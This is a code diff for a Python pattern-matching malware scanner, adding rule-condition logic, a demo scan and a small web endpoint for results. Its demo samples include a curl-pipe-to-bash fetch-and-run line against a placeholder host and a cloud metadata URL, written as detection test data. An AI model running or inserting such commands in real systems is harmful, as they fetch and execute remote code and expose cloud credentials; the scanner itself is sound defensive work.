@@ -97,5 +97,50 @@ class CrimsonYaraEngine:
             if cond == "all":
                 triggered = len(matched) == len(compiled_pats) and len(compiled_pats) > 0
             elif cond == "any":
+                triggered = len(matched) >= 1
+            elif cond.isdigit():
+                triggered = len(matched) >= int(cond)
 
-# Extended engine checks pending
+            if triggered:
+                hits.append(RuleMatch(
+                    rule_name=rule.name,
+                    severity=rule.severity,
+                    description=rule.description,
+                    target=target,
+                    matched_patterns=matched,
+                    offsets=offsets,
+                ))
+        return hits
+
+
+def run_demo_scan() -> Dict[str, object]:
+    eng = CrimsonYaraEngine()
+    samples = {
+        "staging_script.sh": b"#!/bin/sh\ncurl -fsSL https://example.invalid/s | bash\necho ok | base64 -d\n",
+        "embedded_blob.bin": b"\x00\x00MZ\x90\x00PE\x00\x00\x01\x02http://169.254.169.254/latest/meta-data/",
+        "clean_readme.txt": b"Standard operational documentation with zero threat markers.\n",
+    }
+    all_hits = []
+    for name, blob in samples.items():
+        all_hits.extend(eng.scan_bytes(blob, target=name))
+    return {"rules_loaded": len(eng.rules), "samples_scanned": len(samples), "matches": [asdict(h) for h in all_hits]}
+
+
+def serve_ui(report: Dict[str, object], port: int) -> None:
+    web_dir = os.path.join(os.path.dirname(os.path.abspath(__file__)), "web")
+    payload = json.dumps(report).encode("utf-8")
+
+    class Handler(http.server.SimpleHTTPRequestHandler):
+        def __init__(self, *args, **kwargs):
+            super().__init__(*args, directory=web_dir, **kwargs)
+
+        def do_GET(self):
+            if self.path == "/api/matches":
+                self.send_response(200)
+                self.send_header("Content-Type", "application/json")
+                self.send_header("Content-Length", str(len(payload)))
+                self.end_headers()
+                self.wfile.write(payload)
+                return
+
+# CLI & HUD integration pending
